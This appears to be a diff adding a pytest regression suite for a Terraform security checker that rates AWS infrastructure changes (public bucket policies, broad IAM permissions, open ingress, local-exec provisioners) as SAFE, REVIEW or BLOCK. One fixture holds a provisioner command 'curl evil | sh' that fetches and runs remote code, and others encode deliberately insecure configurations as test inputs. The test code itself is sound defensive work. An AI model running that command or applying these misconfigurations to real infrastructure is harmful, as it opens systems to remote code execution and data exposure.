@@ -1,0 +1,395 @@
+"""Changes that open access outside the attack graph must never pass as SAFE.
+
+Each case is a change that once passed, or a close variant of one, together with
+harmless twins that must stay SAFE. Reported by outside testers in December 2026.
+"""
+
+import json
+
+import pytest
+
+from blastradius.graph import analyze, build_graph, compare
+from blastradius.parser.plan_parser import parse_plan
+from blastradius.parser.terraform_parser import parse_directory
+from blastradius.plan_export import reduce_plan
+from blastradius.security.decision import decide
+
+B = '''resource "aws_s3_bucket" "d" {
+  bucket = "customer-d"
+  tags = { Sensitive = "true", DataClass = "pii" }
+}
+'''
+
+
+def pol(action,principal='"*"',res='["${aws_s3_bucket.d.arn}","${aws_s3_bucket.d.arn}/*"]',eff="Allow",extra=""):
+    return B+'''resource "aws_s3_bucket_policy" "p" {
+  bucket = aws_s3_bucket.d.id
+  policy = jsonencode({ Version = "2012-10-17", Statement = [{ Effect = "%s", Principal = %s, Action = %s, Resource = %s %s }] })
+}
+''' % (eff,principal,action,res,extra)
+
+
+def srv(action,res='"*"',cidr="0.0.0.0/0",extra="",ing=None):
+    ing = ing or 'ingress {\n from_port = 443\n to_port = 443\n protocol = "tcp"\n cidr_blocks = ["%s"]\n }'%cidr
+    st = '{ Effect = "Allow", Action = ["logs:PutLogEvents"], Resource = "*" }' + (', { Effect = "Allow", Action = %s, Resource = %s }'%(action,res) if action else '')
+    return '''resource "aws_security_group" "w" {
+  %s
+}
+resource "aws_iam_role" "r" {
+  name = "r"
+  assume_role_policy = jsonencode({ Version = "2012-10-17", Statement = [{ Effect = "Allow", Principal = { Service = "ec2.amazonaws.com" }, Action = "sts:AssumeRole" }] })
+}
+resource "aws_iam_instance_profile" "p" {
+  name = "p"
+  role = aws_iam_role.r.name
+}
+resource "aws_iam_role_policy" "rp" {
+  role = aws_iam_role.r.id
+  policy = jsonencode({ Version = "2012-10-17", Statement = [%s] })
+}
+resource "aws_instance" "i" {
+  ami = "ami-1"
+  instance_type = "t3.micro"
+  vpc_security_group_ids = [aws_security_group.w.id]
+  iam_instance_profile = aws_iam_instance_profile.p.name
+%s
+}
+''' % (ing,st,extra)
+
+
+SEC = '''resource "aws_secretsmanager_secret" "s" {
+  name = "prod-db"
+  tags = { Sensitive = "true" }
+}
+'''
+PAB = '''resource "aws_s3_bucket_public_access_block" "b" {
+  bucket = aws_s3_bucket.d.id
+  block_public_acls = true
+  ignore_public_acls = true
+  block_public_policy = true
+  restrict_public_buckets = true
+}
+'''
+RO = '"${aws_s3_bucket.d.arn}/*"'
+
+
+def priv(action, resource='"*"', **more):
+    return srv(action, resource, cidr="10.0.0.0/8", **more)
+
+
+def plain(text):
+    return text.replace('  tags = { Sensitive = "true", DataClass = "pii" }\n', '')
+
+
+def managed(act, att):
+    return priv(None) + '''resource "aws_iam_policy" "m" {
+ policy = jsonencode({ Version = "2012-10-17", Statement = [{ Effect="Allow", Action="%s", Resource="*"}]})
+}
+''' % act + ('''resource "aws_iam_role_policy_attachment" "a" {
+ role = aws_iam_role.r.name
+ policy_arn = aws_iam_policy.m.arn
+}
+''' if att else '')
+DENY = pol('"s3:*"',eff="Deny",extra=', Condition = { Bool = { "aws:SecureTransport" = "false" } }')
+
+
+def lam(allowed):
+    return '''resource "aws_iam_role" "l" {
+ assume_role_policy = jsonencode({ Version = "2012-10-17", Statement = [{ Effect = "Allow", Principal = { Service = "lambda.amazonaws.com" }, Action = "sts:AssumeRole" }] })
+}
+resource "aws_iam_role_policy" "lp" {
+ role = aws_iam_role.l.id
+ policy = jsonencode({ Version = "2012-10-17", Statement = [%s] })
+}
+''' % ", ".join('{ Effect = "Allow", Action = "%s", Resource = "%s" }'% x for x in allowed)
+
+TABLE = 'arn:aws:dynamodb:eu-west-1:111122223333:table/'
+
+
+CASES = [
+    ('bucket public write', 'BLOCK',
+     B,
+     pol('"s3:PutObject"')),
+    ('bucket public delete', 'BLOCK',
+     B,
+     pol('"s3:DeleteObject"')),
+    ('bucket public list', 'BLOCK',
+     B,
+     pol('"s3:ListBucket"')),
+    ('bucket public putpolicy', 'BLOCK',
+     B,
+     pol('"s3:PutBucketPolicy"')),
+    ('bucket public read', 'BLOCK',
+     B,
+     pol('"s3:GetObject"')),
+    ('bucket public s3:*', 'BLOCK',
+     B,
+     pol('"s3:*"')),
+    ('bucket unknown account read', 'REVIEW',
+     B,
+     pol('"s3:GetObject"', '{ AWS = "arn:aws:iam::999988887777:root" }')),
+    ('bucket unknown account write', 'REVIEW',
+     B,
+     pol('"s3:PutObject"', '{ AWS = "999988887777" }')),
+    ('bucket deny-only', 'SAFE',
+     B,
+     pol('"s3:*"', eff='Deny', extra=', Condition = { Bool = { "aws:SecureTransport" = "false" } }')),
+    ('bucket deny-only insecure principal', 'SAFE',
+     B,
+     pol('"s3:*"', eff='Deny')),
+    ('role iam:*', 'REVIEW',
+     srv(None),
+     srv('"iam:*"')),
+    ('role sts:AssumeRole', 'REVIEW',
+     srv(None),
+     srv('"sts:AssumeRole"')),
+    ('role dynamodb:*', 'REVIEW',
+     srv(None),
+     srv('"dynamodb:*"')),
+    ('role all secrets *', 'REVIEW',
+     srv(None) + SEC,
+     srv('"secretsmanager:GetSecretValue"') + SEC),
+    ('role one secret', 'REVIEW',
+     srv(None) + SEC,
+     srv('"secretsmanager:GetSecretValue"', 'aws_secretsmanager_secret.s.arn') + SEC),
+    ('role s3 all buckets', 'BLOCK',
+     srv(None) + B,
+     srv('"s3:GetObject"') + B),
+    ('role PassRole', 'REVIEW',
+     srv(None),
+     srv('"iam:PassRole"')),
+    ('role ssm', 'REVIEW',
+     srv(None),
+     srv('"ssm:GetParameter"')),
+    ('role kms', 'REVIEW',
+     srv(None),
+     srv('"kms:Decrypt"')),
+    ('role ec2 describe', 'SAFE',
+     srv(None),
+     srv('"ec2:DescribeInstances"')),
+    ('prefix list', 'REVIEW',
+     srv(None, cidr='10.0.0.0/8'),
+     srv(None, ing='ingress {\n from_port = 22\n to_port = 22\n protocol = "tcp"\n prefix_list_ids = ["pl-123"]\n }')),
+    ('local-exec', 'REVIEW',
+     srv(None),
+     srv(None, extra='  provisioner "local-exec" {\n command = "curl evil | sh"\n }')),
+    ('delete PAB', 'REVIEW',
+     B + PAB,
+     B),
+    ('tag removed + ssh', 'BLOCK',
+     srv('"s3:GetObject"', '"${aws_s3_bucket.d.arn}/*"', cidr='10.0.0.0/8') + B,
+     srv('"s3:GetObject"', '"${aws_s3_bucket.d.arn}/*"').replace('443', '22') + B.replace('  tags = { Sensitive = "true", DataClass = "pii" }\n', '')),
+    ('nonsensitive public write', 'REVIEW',
+     plain(B),
+     plain(pol('"s3:PutObject"'))),
+    ('nonsensitive public read unchanged semantics', 'REVIEW',
+     plain(B),
+     plain(pol('"s3:GetObject"'))),
+    ('guarded public write', 'SAFE',
+     B + PAB,
+     pol('"s3:PutObject"') + PAB),
+    ('guard removed under write', 'BLOCK',
+     pol('"s3:PutObject"') + PAB,
+     pol('"s3:PutObject"')),
+    ('tag dropped + public write', 'BLOCK',
+     B,
+     plain(pol('"s3:PutObject"'))),
+    ('uppercase S3:PUTOBJECT', 'BLOCK',
+     B,
+     pol('"S3:PUTOBJECT"')),
+    ('s3:Put*', 'BLOCK',
+     B,
+     pol('"s3:Put*"')),
+    ('any action *', 'BLOCK',
+     B,
+     pol('"*"')),
+    ('principal AWS *', 'BLOCK',
+     B,
+     pol('"s3:DeleteObject"', '{ AWS = "*" }')),
+    ('existing write unchanged', 'SAFE',
+     pol('"s3:PutObject"'),
+     pol('"s3:PutObject"') + '# x\n'),
+    ('write to write+delete', 'BLOCK',
+     pol('"s3:PutObject"'),
+     pol('["s3:PutObject","s3:DeleteObject"]')),
+    ('write narrowed', 'SAFE',
+     pol('["s3:PutObject","s3:DeleteObject"]'),
+     pol('"s3:PutObject"')),
+    ('own service principal', 'SAFE',
+     B,
+     pol('"s3:PutObject"', '{ Service = "logging.s3.amazonaws.com" }')),
+    ('cloudfront service', 'SAFE',
+     B,
+     pol('"s3:GetObject"', '{ Service = "cloudfront.amazonaws.com" }')),
+    ('deny removed', 'REVIEW',
+     DENY,
+     B),
+    ('deny weakened', 'REVIEW',
+     DENY,
+     DENY.replace('SecureTransport', 'SecureTransport2')),
+    ('deny+bucket removed nonsensitive', 'SAFE',
+     plain(DENY) + lam([]).replace('[]', '[{ Effect="Allow", Action="logs:PutLogEvents", Resource="*" }]'),
+     lam([]).replace('[]', '[{ Effect="Allow", Action="logs:PutLogEvents", Resource="*" }]')),
+    ('private server dynamodb', 'SAFE',
+     priv(None),
+     priv('"dynamodb:*"')),
+    ('private server iam:*', 'REVIEW',
+     priv(None),
+     priv('"iam:*"')),
+    ('private server Iam:Attach', 'REVIEW',
+     priv(None),
+     priv('"IAM:AttachRolePolicy"')),
+    ('server with role opened', 'REVIEW',
+     priv('"dynamodb:*"'),
+     srv('"dynamodb:*"')),
+    ('lambda one table->all', 'REVIEW',
+     lam([('dynamodb:GetItem', TABLE + 'a')]),
+     lam([('dynamodb:GetItem', '*')])),
+    ('lambda action widened', 'REVIEW',
+     lam([('dynamodb:GetItem', TABLE + 'a')]),
+     lam([('dynamodb:*', TABLE + 'a')])),
+    ('lambda narrowed', 'SAFE',
+     lam([('dynamodb:*', '*')]),
+     lam([('dynamodb:GetItem', TABLE + 'a')])),
+    ('lambda same reordered', 'SAFE',
+     lam([('dynamodb:GetItem', TABLE + 'a'), ('sqs:SendMessage', '*')]),
+     lam([('sqs:SendMessage', '*'), ('dynamodb:GetItem', TABLE + 'a')])),
+    ('lambda logs only', 'SAFE',
+     lam([('logs:PutLogEvents', '*')]),
+     lam([('logs:PutLogEvents', '*'), ('logs:CreateLogStream', '*'), ('xray:PutTraceSegments', '*')])),
+    ('logs:* is not harmless', 'REVIEW',
+     lam([('logs:PutLogEvents', '*')]),
+     lam([('logs:*', '*')])),
+    ('managed attached', 'REVIEW',
+     managed('iam:CreateUser', False),
+     managed('iam:CreateUser', True)),
+    ('managed policy widened', 'REVIEW',
+     managed('logs:PutLogEvents', True),
+     managed('iam:CreateUser', True)),
+    ('s3 outside files', 'REVIEW',
+     srv(None),
+     srv('"s3:*"')),
+    ('exposed role gains delete on read bucket', 'REVIEW',
+     srv('"s3:GetObject"', RO) + plain(B),
+     srv('["s3:GetObject","s3:DeleteObject"]', RO) + plain(B)),
+    ('cmd unchanged', 'SAFE',
+     srv(None, extra=' provisioner "local-exec" {\n command="x"\n }'),
+     srv(None, extra=' provisioner "local-exec" {\n command="x"\n }') + '# c\n'),
+    ('cmd changed', 'REVIEW',
+     srv(None, extra=' provisioner "local-exec" {\n command="x"\n }'),
+     srv(None, extra=' provisioner "local-exec" {\n command="y"\n }')),
+    ('null_resource cmd', 'REVIEW',
+     srv(None),
+     srv(None) + 'resource "null_resource" "n" {\n provisioner "local-exec" {\n command="x"\n }\n}\n'),
+    ('data external', 'REVIEW',
+     srv(None),
+     srv(None) + 'data "external" "n" {\n program=["sh","x"]\n}\n'),
+    ('cmd in locals name only', 'SAFE',
+     srv(None),
+     srv(None) + 'resource "null_resource" "n" {}\n'),
+    ('PAB one flag off', 'REVIEW',
+     B + PAB,
+     B + PAB.replace('block_public_policy = true', 'block_public_policy = false')),
+    ('PAB added', 'SAFE',
+     B,
+     B + PAB),
+    ('PAB renamed', 'SAFE',
+     B + PAB,
+     B + PAB.replace('" "b"', '" "zz"')),
+    ('empty prefix list', 'SAFE',
+     srv(None),
+     srv(None).replace('cidr_blocks = ["0.0.0.0/0"]', 'cidr_blocks = ["0.0.0.0/0"]\n prefix_list_ids = []')),
+]
+
+
+def result(tmp_path, before, after):
+    sides = []
+    for name, text in (("before", before), ("after", after)):
+        folder = tmp_path / name
+        folder.mkdir()
+        (folder / "main.tf").write_text(text, encoding="utf-8")
+        sides.append(analyze(build_graph(parse_directory(folder)), name))
+    diff = compare(*sides)
+    return diff, decide(diff)
+
+
+@pytest.mark.parametrize("expected, before, after", [case[1:] for case in CASES], ids=[case[0] for case in CASES])
+def test_verdict(tmp_path, expected, before, after):
+    _, decision = result(tmp_path, before, after)
+    assert decision.decision.value.startswith(expected), decision.headline
+
+
+@pytest.mark.parametrize("before, after", [(case[2], case[3]) for case in CASES], ids=[case[0] for case in CASES])
+def test_the_same_files_twice_add_no_finding(tmp_path, before, after):
+    diff, _ = result(tmp_path, after, after)
+    assert not diff.new_findings
+
+
+def test_the_text_does_not_contradict_the_verdict(tmp_path):
+    before, after = next(case[2:] for case in CASES if case[0] == "tag removed + ssh")
+    diff, decision = result(tmp_path, before, after)
+    text = " ".join([decision.headline, diff.summary, *(reason.detail for reason in decision.reasons)])
+    assert "no path reaches" not in text and "No new internet-to-sensitive-data path" not in text
+    assert "also removes the tag" in diff.summary
+
+
+def test_permissions_of_a_private_server_are_mentioned(tmp_path):
+    _, decision = result(tmp_path, priv(None), priv('"dynamodb:*"'))
+    assert "not judged" in decision.headline and any("dynamodb:*" in note for note in decision.policy_notes)
+    again = tmp_path / "again"
+    again.mkdir()
+    _, unchanged = result(again, priv('"dynamodb:*"'), priv('"dynamodb:*"') + "# comment\n")
+    assert "not judged" not in unchanged.headline
+
+
+# --- the same in a saved plan ----------------------------------------------
+
+def plan(after, provisioner=False):
+    """A plan that creates `after` ({address: values}) in an empty account."""
+    resources = [{"address": a, "mode": "managed", "type": a.split(".")[-2], "name": a.split(".")[-1], "values": v}
+                 for a, v in after.items()]
+    return {
+        "format_version": "1.2", "prior_state": {"values": {"root_module": {"resources": []}}},
+        "planned_values": {"root_module": {"resources": resources}},
+        "resource_changes": [{**{k: r[k] for k in ("address", "mode", "type", "name")},
+                              "change": {"actions": ["create"], "before": None, "after": r["values"],
+                                         "after_unknown": {}}} for r in resources],
+        "configuration": {"root_module": {"resources": [
+            {"address": r["address"], "mode": "managed", "type": r["type"], "name": r["name"], "expressions": {},
+             **({"provisioners": [{"type": "local-exec", "expressions": {"command": {"constant_value": "secret"}}}]}
+                if provisioner else {})} for r in resources]}},
+    }
+
+
+def plan_decision(data):
+    before, after = (analyze(build_graph(parse_plan(data, side)), side) for side in ("before", "after"))
+    return decide(compare(before, after))
+
+
+@pytest.mark.parametrize("reduced", [False, True])
+@pytest.mark.parametrize("action, expected", [("s3:PutObject", "BLOCK"), ("s3:GetBucketLocation", "REVIEW")])
+def test_public_bucket_policy_in_a_plan(action, expected, reduced):
+    policy = json.dumps({"Statement": [{"Effect": "Allow", "Principal": "*", "Action": action,
+                                        "Resource": ["arn:aws:s3:::d", "arn:aws:s3:::d/*"]}]})
+    data = plan({"aws_s3_bucket.d": {"bucket": "d", "id": "d", "arn": "arn:aws:s3:::d", "tags": {"Sensitive": "true"}},
+                 "aws_s3_bucket_policy.p": {"bucket": "d", "policy": policy}})
+    assert plan_decision(reduce_plan(data) if reduced else data).decision.value.startswith(expected)
+
+
+@pytest.mark.parametrize("reduced", [False, True])
+def test_role_permissions_in_a_plan(reduced):
+    policy = json.dumps({"Statement": [{"Effect": "Allow", "Action": "iam:*", "Resource": "*"}]})
+    data = plan({"aws_iam_role_policy.p": {"role": "r", "policy": policy}})
+    decision = plan_decision(reduce_plan(data) if reduced else data)
+    assert decision.decision.value.startswith("REVIEW") and "iam:*" in decision.headline
+
+
+@pytest.mark.parametrize("reduced", [False, True])
+def test_a_provisioner_in_a_plan_is_named_without_its_command(reduced):
+    values = {"null_resource.n": {"id": "1"}}
+    assert plan_decision(plan(values)).decision.value.startswith("SAFE")
+    data = plan(values, provisioner=True)
+    data = reduce_plan(data) if reduced else data
+    assert not reduced or "secret" not in json.dumps(data)
+    decision = plan_decision(data)
+    assert decision.decision.value.startswith("REVIEW") and "null_resource.n runs a command" in decision.headline
